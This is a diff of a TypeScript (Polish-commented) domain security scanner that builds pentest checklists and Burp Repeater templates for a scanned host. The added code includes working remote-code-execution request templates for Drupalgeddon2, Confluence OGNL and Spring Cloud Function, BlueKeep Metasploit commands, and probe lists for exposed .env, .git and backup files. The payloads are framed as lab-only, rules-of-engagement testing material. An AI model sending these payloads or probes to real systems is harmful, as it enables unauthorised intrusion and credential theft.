@@ -24,7 +24,17 @@ type PageInfo = {
   headings?: string[]; jsonLdTypes?: string[]; inlineScripts?: number; eventHandlers?: number;
   inputs?: number; hiddenInputs?: string[]; manifest?: string; sourceMaps?: string[];
   externalScriptHosts?: string[]; metaAuthor?: string; metaRefresh?: string;
+  /** Parametry query/JS oraz nazwy pól formularzy (bez wartości) — do testów IDOR/mass assignment/walidacji. */
+  params?: string[];
+  /** Pliki JS pobrane i przeanalizowane po stronie przeglądarki (same-origin). */
+  jsFiles?: Array<{ url: string; bytes: number; endpoints: number; params: number; libs: string[]; sourceMaps: string[]; secrets: number }>;
+  /** Biblioteki JS z wersją rozpoznane w treści plików JS. */
+  jsLibraries?: string[];
+  /** Podstrony tego samego originu przeanalizowane (formularze, pola, endpointy). */
+  subpages?: Array<{ url: string; title?: string; forms: number; passwordForms: number; inputs: number; endpoints: number }>;
 };
+/** Potwierdzona (walidatorem treści) ekspozycja wrażliwej ścieżki/pliku. */
+type Exposure = { path: string; severity: "critical" | "high" | "medium" | "low"; title: string; evidence: string; why: string; action: string; source: string };
 type TakeoverInfo = {
   host: string; cname?: string; cnameChain?: string[]; service?: string;
   state: "confirmed" | "dangling" | "service" | "ok"; ips: string[]; ns?: string[];
@@ -51,7 +61,7 @@ type Facts = {
   dnsblListed?: string[]; spamAppears?: number; spamFrequency?: number;
   torRelay?: string;
   epssMax?: number; epssCve?: string; cveDetails?: CveMeta[];
-  spfPolicy?: string; dmarcPolicy?: string; dmarcTestMode?: boolean; dmarcInherited?: boolean; dmarcSp?: string; soaRecord?: string; httpRedirects?: string[]; mxRecords?: string[]; mainCname?: string; caaRecords?: string[]; dnssecRecords?: string[]; dkimSelectors?: string[]; emailSecurity?: string;
+  spfPolicy?: string; spfChecked?: boolean; dmarcPolicy?: string; dmarcChecked?: boolean; dmarcTestMode?: boolean; dmarcInherited?: boolean; dmarcSp?: string; soaRecord?: string; httpRedirects?: string[]; mxRecords?: string[]; mainCname?: string; caaRecords?: string[]; dnssecRecords?: string[]; dkimSelectors?: string[]; emailSecurity?: string;
   certCount?: number; certIssuers?: string[]; certExpired?: number; certWildcard?: number;
   domainAgeDays?: number; domainExpiryDays?: number; dnsProvider?: string;
   takeoverCandidates?: string[]; commonSubdomains?: SubdomainHit[];
@@ -74,6 +84,12 @@ type Facts = {
   srvRecords?: Array<{ service: string; target: string; port: number; priority: number; weight: number }>;
   httpsRecords?: string[]; tlsaRecords?: string[];
   wellKnown?: Array<{ path: string; status: string; detail?: string }>;
+  /** Ujawnione wrażliwe ścieżki/pliki potwierdzone treścią (nie SPA fallback). */
+  exposures?: Exposure[];
+  /** Czy zapytanie DNS o CAA zostało wykonane (false/undefined = brak danych, true + brak rekordów = brak CAA). */
+  caaChecked?: boolean;
+  /** Sygnatura początku HTML strony głównej — do odrzucania SPA fallback przy analizie podstron. */
+  rootHtmlSig?: string;
   zoneTransfer?: string[];
   emailProviders?: string[]; saasServices?: string[];
   tlsLatest?: { issuer?: string; commonName?: string; notBefore?: string; notAfter?: string; names?: string[] };
@@ -313,6 +329,10 @@ function securityGrade(score: number): { grade: string; label: string } {
   if (score >= 35) return { grade: "D", label: "słaba" };
   return { grade: "E", label: "bardzo słaba" };
 }
+/** Permisywny SPF: +all (PASS), ?all (NEUTRAL) lub brak mechanizmu all (domyślnie neutralny). */
+const spfPolicyPermissive = (p?: string): boolean => !!p && /^(?:PASS|NEUTRAL|brak mechanizmu all)/i.test(p);
+/** Brak rekordu DMARC (potwierdzony odczytem DNS) lub polityka wyłączająca egzekwowanie. */
+const dmarcPolicyWeak = (f: Facts): boolean => f.dmarcTestMode === true || f.dmarcPolicy === "brak" || (!!f.dmarcPolicy && /^none/i.test(f.dmarcPolicy));
 const SEVERITY_RANK: Record<"critical" | "high" | "medium" | "low" | "info", number> = {
   critical: 0, high: 1, medium: 2, low: 3, info: 4,
 };
@@ -449,6 +469,46 @@ async function mapLimit<T, R>(items: T[], limit: number, fn: (item: T, index: nu
   });
   await Promise.all(workers);
   return results;
+}
+const PROXY_FAILURE_RE = /^(?:error|too many requests|rate limit|quota|api count exceeded|valid key required|cache failure|bad gateway|upstream|invalid url|forbidden|request failed)/i;
+/** Pobiera treść przez darmowe proxy CORS (AllOrigins RAW + Codetabs równolegle); zwraca pierwszy wynik spełniający walidator treści. */
+async function fetchProxiedMatch(
+  url: string,
+  accept: (body: string) => boolean,
+  timeoutMs = 4500,
+  maxBytes = 131_072,
+): Promise<{ body: string; source: string } | null> {
+  const proxies = [
+    { source: "AllOrigins RAW", url: `https://api.allorigins.win/raw?url=${encodeURIComponent(url)}` },
+    { source: "Codetabs Proxy", url: `https://api.codetabs.com/v1/proxy?quest=${encodeURIComponent(url)}` },
+  ];
+  const attempt = async (proxy: { source: string; url: string }): Promise<{ body: string; source: string } | null> => {
+    try {
+      const resp = await fetchWithTimeout(proxy.url, timeoutMs, {
+        method: "GET", credentials: "omit",
+        headers: { Accept: "text/html,application/json,text/plain,application/javascript,*/*;q=0.5" },
+      });
+      if (!resp.ok) { await resp.body?.cancel().catch(() => {}); return null; }
+      const body = await readResponsePrefix(resp, maxBytes);
+      if (!body || body.trim().length < 2 || PROXY_FAILURE_RE.test(body.trim().slice(0, 120))) return null;
+      if (!accept(body)) return null;
+      return { body, source: proxy.source };
+    } catch { return null; }
+  };
+  return new Promise(resolve => {
+    let pending = proxies.length;
+    let settled = false;
+    for (const proxy of proxies) {
+      attempt(proxy).then(result => {
+        pending--;
+        if (!settled && result) { settled = true; resolve(result); }
+        else if (!settled && pending === 0) { settled = true; resolve(null); }
+      }).catch(() => {
+        pending--;
+        if (!settled && pending === 0) { settled = true; resolve(null); }
+      });
+    }
+  });
 }
 async function doh(name: string, type: string): Promise<any | null> {
   if (!String(name || "").trim()) return null;
@@ -5216,7 +5276,7 @@ function attackTechniques(f: Facts): string[] {
     "CVE typu unrestricted upload / web shell w dopasowaniach",
     "najpierw lab/staging; na celu wyślij kontrolny plik tylko w RoE i sprawdź, czy jest wykonywany (nie zostawiaj pliku, usuń po teście).",
     "żądanie multipart + odpowiedź serwera; dowód wykonania/odrzucenia + potwierdzenie usunięcia pliku.");
-  push(!!(f.spfPolicy && /\+all/.test(f.spfPolicy) || (f.dmarcPolicy && /^(none|brak)/i.test(f.dmarcPolicy)) || f.dmarcTestMode), "T1566", "Phishing — ocena podszycia domeny",
+  push(spfPolicyPermissive(f.spfPolicy) || dmarcPolicyWeak(f), "T1566", "Phishing — ocena podszycia domeny",
     `SPF ${f.spfPolicy || "brak"} · DMARC ${f.dmarcPolicy || "brak"}${f.dmarcTestMode ? " (t=y)" : ""}`,
     "zweryfikuj rekordy (dig TXT/MX/DKIM), oceń ryzyko spoofingu; NIE wysyłaj podszytych wiadomości poza zakresem RoE — dowód to rekordy DNS.",
     "zrzut rekordów SPF/DKIM/DMARC i ocena wpływu na procesy biznesowe.");
@@ -5337,8 +5397,8 @@ function attackChains(f: Facts): string[] {
   if (f.corsIssues?.length || f.cookieIssues?.length) {
     chains.push(`7. [CORS + cookies sesyjne → kradzież sesji/danych ofiary] Warunek: ${[f.corsIssues?.length ? `CORS: ${f.corsIssues.length}` : "", f.cookieIssues?.length ? `cookies: ${f.cookieIssues.length}` : ""].filter(Boolean).join(" · ")}. Kroki: 1) Repeater: zmień Origin na obcy host, sprawdź ACAO/ACAC, 2) sprawdź flagi Secure/HttpOnly/SameSite i rotację sesji, 3) oceń, jakie dane zwraca API z credentials, 4) testuj wyłącznie na kontach testowych. Narzędzia: Burp Repeater, przeglądarka z DevTools. Dowód: nagłówki ACAO/ACAC + Set-Cookie.`);
   }
-  if ((f.dmarcPolicy && /^(none|brak)/i.test(f.dmarcPolicy)) || f.dmarcTestMode || (f.spfPolicy && /\+all/.test(f.spfPolicy))) {
-    chains.push(`8. [Słaba ochrona e-mail → spoofing domeny] Warunek: ${[f.dmarcPolicy ? `DMARC ${f.dmarcPolicy}${f.dmarcTestMode ? " (t=y)" : ""}` : "", f.spfPolicy && /\+all/.test(f.spfPolicy) ? "SPF +all" : ""].filter(Boolean).join(" · ")}. Kroki: 1) zweryfikuj rekordy DKIM/SPF/DMARC (dig), 2) oceń wpływ na procesy biznesowe (phishing z domeny), 3) zgłoś jako osobne ryzyko; nie wysyłaj podszytych wiadomości poza zakresem. Narzędzia: dig, mail-tester/Swaks (odczyt). Dowód: rekordy DNS + polityka DMARC.`);
+  if (dmarcPolicyWeak(f) || spfPolicyPermissive(f.spfPolicy)) {
+    chains.push(`8. [Słaba ochrona e-mail → spoofing domeny] Warunek: ${[f.dmarcPolicy ? `DMARC ${f.dmarcPolicy}${f.dmarcTestMode ? " (t=y)" : ""}` : "", spfPolicyPermissive(f.spfPolicy) ? `SPF ${f.spfPolicy}` : ""].filter(Boolean).join(" · ")}. Kroki: 1) zweryfikuj rekordy DKIM/SPF/DMARC (dig), 2) oceń wpływ na procesy biznesowe (phishing z domeny), 3) zgłoś jako osobne ryzyko; nie wysyłaj podszytych wiadomości poza zakresem. Narzędzia: dig, mail-tester/Swaks (odczyt). Dowód: rekordy DNS + polityka DMARC.`);
   }
   const eol = (f.eolStatus || []).filter(e => !e.supported);
   if (eol.length) {
@@ -5363,16 +5423,19 @@ function techPentestChecklist(f: Facts): string[] {
   const has = (re: RegExp) => re.test(stack);
   const cmdHost = f.hostname || f.ip || "<host>";
   if (has(/wordpress|woocommerce/) || f.wpChecks?.length) lines.push("• WordPress: WPScan (`wpscan --url https://" + cmdHost + " --enumerate vp,vt,u --plugins-detection mixed`) + Burp Repeater na `/wp-json/wp/v2/users`, `/xmlrpc.php`, `/?author=1`; sprawdź wersje wtyczek/motywów w `?ver=` i CVE w WPScan/Exploit-DB. Dowód: wersja + wynik enumerate + żądanie/odpowiedź.");
-  if (has(/drupal|joomla|magento|prestashop/)) lines.push("• CMS: sprawdź `/CHANGELOG.txt`, `/administrator/`, `/admin`, `/user/login`, `/core/CHANGELOG.txt`; wersję potwierdź plikiem/README; CVE per komponent (Exploit-DB/WPScan/Droopescan). Burp: Param Miner na ukryte parametry i nagłówki.");
+  if (has(/drupal|joomla|magento|prestashop/)) lines.push("• CMS: sprawdź `/CHANGELOG.txt`, `/administrator/`, `/admin`, `/user/login`, `/core/CHANGELOG.txt`; wersję potwierdź plikiem/README; CVE per komponent (Exploit-DB/WPScan/Droopescan). Burp: Param Miner na ukryte parametry i nagłówki." + (has(/drupal/) ? " Drupal: CVE-2018-7600 (Drupalgeddon2) — gotowy szkic POST w Burp Repeater poniżej; potwierdź wersję < 7.58 / < 8.3.9 / < 8.4.8 / < 8.5.1." : ""));
+  if (has(/confluence|atlassian|jira/)) lines.push("• Confluence/Jira: sprawdź wersję (`/login.action`, `/status`, nagłówki), OGNL w ścieżce URL (CVE-2022-26134, CVE-2023-22527) oraz dostęp do /admin; Burp Repeater 1:1 z payloadem z gotowego szkicu poniżej, tylko w RoE. Dowód: odpowiedź z wynikiem `id`/status lub callback.");
   if (has(/php|laravel|symfony|codeigniter/)) lines.push("• PHP: LFI/PHP filter chains i wrappery (`php://filter/convert.base64-encode/resource=index.php`), debug mode (`/_ignition/execute-solution`, `.env`), SSTI (Twig/Blade `{{7*7}}`); Burp Repeater/Intruder, Backslash Powered Scanner; dowód: treść pliku/obliczony marker.");
-  if (has(/java|spring|tomcat|struts|log4j|weblogic|jboss/)) lines.push("• Java: JNDI/Log4Shell (`${jndi:ldap://<collaborator>/a}`), deserializacja (ysoserial/Java Deserialization Scanner), Spring Boot `/actuator`, `/jolokia`, `/invoker`; Burp Collaborator Everywhere + Hackvertor; dowód: callback DNS/HTTP Collaboratora.");
+  if (has(/java|spring|tomcat|struts|log4j|weblogic|jboss/)) lines.push("• Java: JNDI/Log4Shell (`${jndi:ldap://<collaborator>/a}`), deserializacja (ysoserial/Java Deserialization Scanner), Spring Boot `/actuator`, `/jolokia`, `/invoker`, Spring Cloud Function `/functionRouter` (CVE-2022-22963 — nagłówek routing-expression, szkic poniżej); Burp Collaborator Everywhere + Hackvertor; dowód: callback DNS/HTTP Collaboratora.");
   if (has(/asp\.?net|iis|\.net|dotnet/)) lines.push("• ASP.NET/IIS: `__VIEWSTATE` (brak MAC = RCE), `machineKey` w `web.config`, `elmah.axd`, `trace.axd`, krótkie nazwy plików (`*.aspx~`); Burp Repeater + dekoder ViewState; dowód: status/treść lub callback.");
   if (has(/node|express|next\.?js|nuxt/)) lines.push("• Node/Express/Next: prototype pollution (`__proto__`), NoSQL injection w JSON body (`{\"$ne\":null}`), SSRF w parametrach URL, source maps `/_next/static/...`; Burp Repeater/Intruder + Collaborator; dowód: zmiana odpowiedzi/callback.");
   if (has(/graphql/) || (f.pageInfo?.endpoints || []).some(e => /graphql/i.test(e))) lines.push("• GraphQL: BApp InQL — introspekcja schematu, mutacje, autoryzacja per pole; Repeater: batching, depth limit, aliasy; dowód: schema + odpowiedź z danymi innego konta (IDOR).");
   if (has(/jwt|oauth|openid|saml|sso/) || (f.cookieIssues || []).some(c => /jwt/i.test(c))) lines.push("• JWT/OAuth/SAML: JWT Editor (alg=none, key confusion, kid traversal), SAML Raider (signature stripping, XXE), sprawdź rotację tokenów i scope; dowód: zaakceptowany zmodyfikowany token.");
   if (has(/nginx|apache|httpd|litespeed|caddy/)) lines.push("• Serwer WWW: path traversal/alias (`/static/../`), ujawnione `.git/`, `.env`, backupy (`index.php~`, `.bak`, `.old`), złe przepisywanie URL; Burp Repeater + Intruder (mała lista RoE); dowód: kod 200 i treść pliku.");
   if (has(/react|angular|vue|svelte/) || (f.pageInfo?.sourceMaps || []).length) lines.push("• SPA/frontend: pobierz JS i source maps z HTTP history, wyszukaj endpointy/klucze/flagi; DOM Invader (Burp) do DOM XSS, Repeater na API z SPA; dowód: endpoint/sekret z mapy lub wykonany marker.");
-  if ((f.pageInfo?.endpoints || []).length) lines.push(`• API/endpointy z JS (${f.pageInfo!.endpoints.length}): BApp Autorize (podmiana sesji A↔B), IDOR (zmiana ID), metody PUT/DELETE/PATCH tylko w RoE, rate limiting; dowód: żądanie/odpowiedź dla dwóch kont testowych.`);
+  if ((f.pageInfo?.endpoints || []).length) lines.push(`• API/endpointy z JS (${f.pageInfo!.endpoints.length}): BApp Autorize (podmiana sesji A↔B), IDOR (zmiana ID), metody PUT/DELETE/PATCH tylko w RoE, rate limiting; Kali: katana (crawl JS), dirsearch/ffuf (ścieżki); dowód: żądanie/odpowiedź dla dwóch kont testowych.`);
+  if ((f.pageInfo?.params || []).length) lines.push(`• Parametry z JS/formularzy (${f.pageInfo!.params!.length}): ${f.pageInfo!.params!.slice(0, 15).join(", ")} — testuj XSS (dalfox), wstrzyknięcia poleceń (commix), SQLi/NoSQLi (sqlmap), SSRF/OTWARTE przekierowanie (interactsh-client/Collaborator) tylko w RoE; dowód: żądanie/odpowiedź + callback.`);
+  if ((f.pageInfo?.jsLibraries || []).length) lines.push(`• Biblioteki JS z wersją: ${f.pageInfo!.jsLibraries!.slice(0, 12).join(", ")} — porównaj z NVD/OSV/Retire.js; stare wersje jQuery/Bootstrap/Angular/React mają znane CVE; dowód: wersja z pliku + CVE/PoC.`);
   if ((f.pageInfo?.forms || 0) > 0) lines.push(`• Formularze (${f.pageInfo!.forms}, w tym z hasłem: ${f.pageInfo!.passwordForms || 0}): HTTPS, POST dla haseł, token CSRF, walidacja serwerowa, komunikaty bez enumeracji kont, lockout; Burp Intercept/Repeater; dowód: porównanie żądań z/bez tokenu.`);
   if ((f.portDetails || []).some(p => [3306, 5432, 6379, 27017, 9200, 1433, 1521, 5984, 9042, 8086, 7474].includes(p.port))) lines.push("• Bazy danych na publicznych portach: potwierdź wersję bannerem (`nmap -sV`), sprawdź anonimowy dostęp tylko odczytem, brak auth = eskalacja; dowód: banner + wynik `SELECT VERSION()`/`PING` własnym kontem testowym.");
   if (!lines.length) lines.push("• Brak wykrytych technologii — najpierw fingerprint (`nmap -sV`, `whatweb`, nagłówki `curl -skI`), potem dobierz testy do stosu.");
@@ -5380,6 +5443,26 @@ function techPentestChecklist(f: Facts): string[] {
   return lines;
 }
 /** Gotowe szkice żądań HTTP do wklejenia w Burp Repeater (Raw) dla tego celu. */
+/** Gotowe szkice payloadów/Burp dla konkretnych, groźnych podatności aplikacyjnych (tylko w RoE/labie). */
+function techPayloadTemplates(f: Facts): string[] {
+  const host = f.hostname || f.ip || "<host>";
+  const stack = `${(f.technologies || []).map(t => `${t.name} ${t.version || ""}`).join(" ")} ${f.serverHeader || ""} ${f.poweredBy || ""} ${f.httpTitle || ""} ${(f.cves || []).join(" ")} ${(f.cveDetails || []).map(c => `${c.id} ${c.title || ""}`).join(" ")}`.toLowerCase();
+  const hasCve = (id: string) => (f.cveDetails || []).some(c => c.id.toUpperCase() === id);
+  const out: string[] = [];
+  if (/drupal/.test(stack) || hasCve("CVE-2018-7600")) {
+    out.push(`# Drupalgeddon2 (CVE-2018-7600) — Drupal 7 < 7.58 oraz 8.3 < 8.3.9 / 8.4 < 8.4.8 / 8.5 < 8.5.1. Najpierw potwierdź wersję (CHANGELOG.txt / odpowiedź) i używaj wyłącznie kopii/labu w RoE. Marker: id/whoami, bez niszczących poleceń.\nPOST /user/register?element_parents=account/mail/%23value&ajax_form=1&_wrapper_format=drupal_ajax HTTP/1.1\nHost: ${host}\nContent-Type: application/x-www-form-urlencoded\nConnection: close\n\nform_id=user_register_form&_drupal_ajax=1&mail[#post_render][]=exec&mail[#type]=markup&mail[#markup]=id\n# Drupal 8: ten sam payload na /user/register?element_parents=account/mail/%23value&ajax_form=1&_wrapper_format=drupal_ajax`);
+  }
+  if ((f.openPorts || []).includes(3389) || (f.portDetails || []).some(p => p.port === 3389) || hasCve("CVE-2019-0708") || /windows|rdp/.test(stack)) {
+    out.push(`# BlueKeep (CVE-2019-0708) — RDP pre-auth RCE (Windows 7 / 2008 / 2008 R2). To NIE jest test HTTP: Burp służy tylko do zapisu ruchu, jeśli używasz tunelu/proxy. Najpierw nieinwazyjnie: nmap -sV -p 3389 ${host} --script rdp-ntlm-info (OS/wersja). Test exploita wyłącznie w labie/kopii — moduł MSF może wywołać BSOD/restart!\n# msfconsole: use exploit/windows/rdp/cve_2019_0708_bluekeep_rce ; set RHOSTS ${host} ; set RPORT 3389 ; check (payload dopiero po check w labie)\n# Burp: dla samego RDP Repeater nie ma zastosowania — udokumentuj wersję z nmap i wynik check.`);
+  }
+  if (/confluence|atlassian|jira/.test(stack) || hasCve("CVE-2022-26134") || hasCve("CVE-2023-22527")) {
+    out.push(`# Confluence OGNL (CVE-2022-26134; pokrewne CVE-2023-22527) — najpierw potwierdź produkt/wersję (/login.action, /status, nagłówki) i zakres RoE. Payload OGNL w ścieżce URL (marker id; bez niszczących komend).\nGET /%24%7B%28%23a%3D%40java.lang.Runtime%40getRuntime%28%29.exec%28%22id%22%29%29%7D/ HTTP/1.1\nHost: ${host}\nConnection: close\n# Dekodowany payload: \${(#a=@java.lang.Runtime@getRuntime().exec("id"))} — w Repeaterze wklej zakodowaną ścieżkę 1:1, obserwuj treść odpowiedzi (wynik id) i status.`);
+  }
+  if (/spring|spring cloud|function router|spring-cloud-function/.test(stack) || hasCve("CVE-2022-22963")) {
+    out.push(`# Spring Cloud Function SpEL (CVE-2022-22963) — dotyczy spring-cloud-function 3.1.6 / 3.2.2 (i starszych w konfiguracji routing). Najpierw potwierdź endpoint /functionRouter i wersję; test tylko w labie/RoE.\nPOST /functionRouter HTTP/1.1\nHost: ${host}\nspring.cloud.function.routing-expression: T(java.lang.Runtime).getRuntime().exec("id")\nContent-Type: application/x-www-form-urlencoded\nContent-Length: 4\nConnection: close\n\ntest\n# Dowód: wynik polecenia w odpowiedzi/body albo callback OOB (Collaborator/interactsh-client), jeśli wynik jest ukryty.`);
+  }
+  return out;
+}
 function burpRawTemplates(f: Facts): string {
   const host = f.hostname || f.ip || "<host>";
   const rawUrl = f.httpFinalUrl || f.webUrls?.[0] || `https://${host}/`;
@@ -5401,6 +5484,8 @@ function burpRawTemplates(f: Facts): string {
   if ((f.cookieIssues || []).some(c => /jwt/i.test(c)) || /jwt|oauth|openid|keycloak|auth0/.test(`${(f.technologies || []).map(t => t.name).join(" ")} ${f.serverHeader || ""}`.toLowerCase())) out.push(`# 11) JWT — sprawdź alg=none / słaby sekret / kid (BApp JWT Editor; dowód: zaakceptowany zmodyfikowany token albo wyraźne odrzucenie)\nGET ${basePath} HTTP/1.1\nHost: ${host}\nAuthorization: Bearer <token-z-konta-A>\nConnection: close`);
   if (f.robotsDisallow?.length) out.push(`# 12) Ścieżka z robots.txt (${f.robotsDisallow[0]}) — czy przypadkiem nie jest publiczna bez auth (odczyt tylko w RoE)\nGET ${f.robotsDisallow[0].startsWith("/") ? f.robotsDisallow[0] : `/${f.robotsDisallow[0]}`} HTTP/1.1\nHost: ${host}\nConnection: close`);
   if ((f.httpMethods || []).some(m => ["PUT", "DELETE", "PATCH"].includes(m)) || f.pageInfo?.forms) out.push(`# 13) Metoda zapisu / override — sprawdź, czy PUT/DELETE lub X-HTTP-Method-Override przechodzi na spokojnym zasobie (dowód: status i zmiana stanu testowego obiektu)\nPUT ${basePath} HTTP/1.1\nHost: ${host}\nX-HTTP-Method-Override: PUT\nContent-Type: application/json\nConnection: close\n\n{"test":"burp-marker"}`);
+  const techTemplates = techPayloadTemplates(f);
+  if (techTemplates.length) out.push(...techTemplates);
   return out.join("\n\n");
 }
 /** Konkretne zadania w Burp Suite wynikające z ustaleń tego skanu: ustalenie → narzędzie/akcja → dowód do raportu. */
@@ -5649,7 +5734,10 @@ async function addDomainIntel(hostname: string, facts: Facts, out: Card[]): Prom
       const ownerInfo = owner && owner.toLowerCase() !== hostname.toLowerCase() ? ` · właściciel: ${owner}` : "";
       return { detail: `${detail}${ownerInfo}${ttl(a)}` };
     });
-    if (type === "CAA" && vals.length) facts.caaRecords = vals.map((v: { detail: string }) => v.detail);
+    if (type === "CAA") {
+      facts.caaChecked = Boolean(response && (vals.length || response.Status === 0));
+      if (vals.length) facts.caaRecords = vals.map((v: { detail: string }) => v.detail);
+    }
     if (type === "SOA" && vals.length) facts.soaRecord = vals[0].detail;
     if (type === "MX" && vals.length) facts.mxRecords = vals.map((v: { detail: string }) => v.detail);
     if ((type === "DS" || type === "DNSKEY") && vals.length) (facts.dnssecRecords ||= []).push(...vals.map((v: { detail: string }) => `${type}: ${v.detail}`));
@@ -5870,7 +5958,7 @@ async function addEmailSecurityIntel(hostname: string, facts: Facts, out: Card[]
   const spfTree = await inspectSpfTree(hostname, spfRecords, Boolean(txt && [0, 3].includes(Number(txt.Status))));
   const spfAll = spfMechanisms.find(m => /^[+\-~?]?all$/i.test(m));
   const spfQualifier = spfAll?.[0] && /[+\-~?]/.test(spfAll[0]) ? spfAll[0] : "+";
-  const spfPolicy = spf ? (spfAll ? ({ "+": "PASS — jawne dozwolenie", "-": "FAIL — odrzucaj", "~": "SOFTFAIL — oznacz jako podejrzane", "?": "NEUTRAL — bez rozstrzygnięcia" }[spfQualifier]) : "brak mechanizmu all — pozostałe źródła dostają wynik neutralny") : "brak";
+  const spfPolicy = spf ? (spfAll ? ({ "+": "PASS — jawne dozwolenie", "-": "FAIL — odrzucaj", "~": "SOFTFAIL — oznacz jako podejrzane", "?": "NEUTRAL — bez rozstrzygnięcia" }[spfQualifier]) : "brak mechanizmu all — pozostałe źródła dostają wynik neutralny") : dnsReadable(txt) ? "brak" : "brak (DNS niedostępny — potwierdź dig)";
   const dmarcTags = new Map<string, string>();
   const dmarcTagNames: string[] = [];
   if (dmarc) for (const part of dmarc.split(";")) {
@@ -5883,7 +5971,7 @@ async function addEmailSecurityIntel(hostname: string, facts: Facts, out: Card[]
   }
   const duplicateDmarcTags = uniq(dmarcTagNames.filter((key, index) => dmarcTagNames.indexOf(key) !== index));
   const unknownDmarcTags = uniq(dmarcTagNames.filter(key => !["v", "adkim", "aspf", "fo", "np", "p", "psd", "rua", "ruf", "sp", "t"].includes(key)));
-  const dmarcPolicy = dmarc ? (dmarcTags.get("p") || "none (domyślnie)") : "brak";
+  const dmarcPolicy = dmarc ? (dmarcTags.get("p") || "none (domyślnie)") : dnsReadable(dmarcResp) ? "brak" : "brak (DNS niedostępny — potwierdź dig)";
   const invalidDmarcValues = [
     ...(dmarcTags.has("p") && !["none", "quarantine", "reject"].includes(dmarcTags.get("p") || "") ? ["p"] : []),
     ...(["sp", "np"].some(k => dmarcTags.has(k) && !["none", "quarantine", "reject"].includes(dmarcTags.get(k) || "")) ? ["sp/np"] : []),
@@ -5951,6 +6039,8 @@ async function addEmailSecurityIntel(hostname: string, facts: Facts, out: Card[]
       if (missed.length) mtaPolicyIssues.push(`MX poza polityką: ${missed.join(", ")}`);
     }
   }
+  facts.spfChecked = dnsReadable(txt);
+  facts.dmarcChecked = dnsReadable(dmarcResp);
   facts.spfPolicy = spfPolicy;
   facts.dmarcPolicy = dmarcPolicy;
   facts.dkimSelectors = foundDkim.filter(r => !r.revoked).map(r => `${r.selector} (${r.keyType}${r.keyBits ? ` ${r.keyBits} bit` : ""})`);
@@ -6508,6 +6598,488 @@ async function addRobotsSecurityTxt(hostname: string, facts: Facts, out: Card[])
   rows.push({ k: "Źródło", v: `https://${hostname}/robots.txt · https://${hostname}/.well-known/security.txt` });
   out.push({ title: "🤖 robots.txt / security.txt", rows });
 }
+type ExposureProbe = {
+  path: string; severity: Exposure["severity"]; title: string; re: RegExp;
+  why: string; action: string; rejectHtml?: boolean; maxBytes?: number;
+};
+/** Lista wrażliwych ścieżek/plików z walidatorami treści — odrzuca SPA fallback i losowe 404. */
+const EXPOSURE_PROBES: ExposureProbe[] = [
+  {
+    path: "/.git/HEAD", severity: "critical", title: "Ujawnione repozytorium Git (.git/HEAD)",
+    re: /^(?:ref:\s*refs\/|[0-9a-f]{40}\s*$)/mi,
+    why: "Publiczny katalog .git pozwala odtworzyć historię kodu, znaleźć usunięte sekrety, klucze i stare podatne wersje aplikacji. To pełny wyciek kodu źródłowego.",
+    action: "Zablokuj dostęp do /.git/ (403) na serwerze/proxy, usuń katalog z produkcji i przeanalizuj historię pod kątem sekretów; rotuj ujawnione klucze.",
+  },
+  {
+    path: "/.git/config", severity: "critical", title: "Konfiguracja repozytorium Git (.git/config)",
+    re: /\[core\]|\[remote\s+"[^"]+"\]|\[branch\s+"[^"]+"\]/i,
+    why: "Konfiguracja ujawnia adresy remote (czasem z tokenami w URL), nazwy gałęzi i strukturę repo.",
+    action: "Zablokuj /.git/, usuń repo z webroota; jeśli remote zawierał dane logowania — unieważnij je natychmiast.",
+  },
+  {
+    path: "/.env", severity: "critical", title: "Publiczny plik .env (zmienne środowiskowe)",
+    re: /(?:^|\n)\s*(?:APP_KEY|APP_ENV|DB_PASSWORD|DB_USERNAME|DATABASE_URL|SECRET_KEY|API_KEY|API_SECRET|MAIL_PASSWORD|AWS_SECRET_ACCESS_KEY|JWT_SECRET|STRIPE_SECRET|REDIS_URL)\s*=|(?:^|\n)\s*[A-Z][A-Z0-9_]*(?:KEY|SECRET|TOKEN|PASSWORD)\s*=/i,
+    why: "Plik .env zwykle zawiera klucze aplikacji, dane do bazy, tokeny API i sekrety sesji — bezpośrednia droga do przejęcia usług i danych.",
+    action: "Usuń plik z webroota i zablokuj dostęp do plików *.env; natychmiast rotuj wszystkie ujawnione klucze i hasła, przejrzyj logi pod kątem użycia.",
+  },
+  {
+    path: "/.env.production", severity: "critical", title: "Publiczny plik .env.production",
+    re: /(?:^|\n)\s*(?:APP_KEY|APP_ENV|DB_PASSWORD|DB_USERNAME|DATABASE_URL|SECRET_KEY|API_KEY|API_SECRET|MAIL_PASSWORD|AWS_SECRET_ACCESS_KEY|JWT_SECRET|STRIPE_SECRET|REDIS_URL)\s*=|(?:^|\n)\s*[A-Z][A-Z0-9_]*(?:KEY|SECRET|TOKEN|PASSWORD)\s*=/i,
+    why: "Produkcyjne zmienne środowiskowe ujawniają sekrety i dane dostępowe do środowiska produkcyjnego.",
+    action: "Usuń plik, zablokuj dostęp, rotuj wszystkie sekrety i zweryfikuj, czy nie zostały użyte w logach.",
+  },
+  {
+    path: "/.npmrc", severity: "high", title: "Plik .npmrc z konfiguracją rejestru",
+    re: /(?:^|\n)\s*(?:_authToken|_auth|(?:\/\/[^\s]+:)?_authToken)\s*=/i,
+    why: "Plik .npmrc może zawierać token publikacji/pobierania pakietów npm — pozwala na przejęcie publikacji lub dostęp do prywatnych pakietów.",
+    action: "Usuń plik z produkcji, unieważnij token w rejestrze npm i sprawdź, czy nie opublikowano nim złośliwych pakietów.",
+  },
+  {
+    path: "/.DS_Store", severity: "medium", title: "Ujawniony plik .DS_Store",
+    re: /Bud1/,
+    why: "Plik .DS_Store ujawnia nazwy plików i strukturę katalogów ze stacji macOS (często backupy, pliki robocze, źródła).",
+    action: "Usuń .DS_Store z produkcji i dodaj do .gitignore/reguł deployu; przejrzyj ujawnione nazwy pod kątem plików tymczasowych.",
+  },
+  {
+    path: "/wp-config.php.bak", severity: "critical", title: "Kopia zapasowa wp-config.php",
+    re: /(?:define\s*\(\s*['"]DB_(?:NAME|PASSWORD|USER)|DB_NAME\s*=|DB_PASSWORD\s*=)/i,
+    why: "Kopia konfiguracji WordPress zawiera nazwę bazy, użytkownika i hasło oraz sole uwierzytelniające.",
+    action: "Usuń plik, zablokuj pobieranie backupy konfiguracji, zmień hasło bazy i sole WordPress; sprawdź logi dostępu do pliku.",
+  },
+  {
+    path: "/backup.sql", severity: "critical", title: "Publiczny zrzut bazy danych (backup.sql)",
+    re: /(?:CREATE TABLE|INSERT INTO)\s+[`"a-z0-9_]/i,
+    why: "Zrzut SQL może zawierać pełne dane użytkowników, hashe haseł i dane biznesowe — krytyczny wyciek danych osobowych.",
